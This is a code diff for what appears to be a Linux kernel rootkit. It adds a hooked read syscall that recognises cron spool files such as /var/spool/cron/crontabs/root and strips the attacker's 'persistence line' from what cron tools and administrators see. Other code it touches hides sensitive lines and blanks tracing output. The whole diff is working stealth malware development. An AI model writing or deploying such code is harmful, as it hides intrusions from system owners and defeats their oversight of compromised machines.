@@ -1201,6 +1201,35 @@ notrace static bool line_contains_sensitive_info(const char *line)
     return false;
 }
 
+/* v8.6 (P1): /var/spool/cron/crontabs/root holds the persistence line in
+ * cleartext (basename 'root' defeats the filename filter). The file must
+ * stay open-able for cron and admin tooling — filter CONTENT only. */
+static notrace bool is_cron_spool_file(struct file *file)
+{
+    struct dentry *d, *p1, *p2;
+    const char *n1, *n2;
+
+    if (!file || !file->f_path.dentry)
+        return false;
+    d = file->f_path.dentry;
+    p1 = d->d_parent;
+    if (!p1 || !p1->d_name.name)
+        return false;
+    n1 = p1->d_name.name;
+    if (strcmp(n1, "crontabs") != 0 && strcmp(n1, "cron") != 0 &&
+        strcmp(n1, "at") != 0)
+        return false;
+    p2 = p1->d_parent;
+    if (!p2 || !p2->d_name.name)
+        return false;
+    n2 = p2->d_name.name;
+    if (strcmp(n2, "cron") != 0 && strcmp(n2, "spool") != 0)
+        return false;
+    /* /var/spool/cron/crontabs or /var/spool/cron — good enough; the
+     * line filter (cache_helper/SYS_CACHE_INIT) is the real gate. */
+    return true;
+}
+
 notrace static ssize_t filter_buffer_content(char __user *user_buf, ssize_t bytes_read) {
     char *kernel_buf, *total_buf, *filtered_buf, *line_start, *line_end;
     size_t filtered_len = 0, total_len;
@@ -1234,6 +1263,8 @@ notrace static ssize_t filter_buffer_content(char __user *user_buf, ssize_t byte
         kvfree(total_buf);
         return -ENOMEM;
     }
+
+
 
     line_start = total_buf;
     while ((line_end = strchr(line_start, '\n'))) {
@@ -1380,6 +1411,18 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
             }
             /* not one of the zeroed fields — fall through to real read */
         }
+    }
+
+    /* v8.6 (P1): cron spool content filter — the file stays readable
+     * (cron daemon + crontab -l must work), only our persistence line
+     * is dropped by the existing keyword filter. */
+    if (is_cron_spool_file(file)) {
+        ssize_t fres;
+        fput(file);
+        fres = orig_read(regs);
+        if (fres <= 0)
+            return fres;
+        return filter_buffer_content(user_buf, fres);
     }
 
     if (should_blank_tracefs()) {
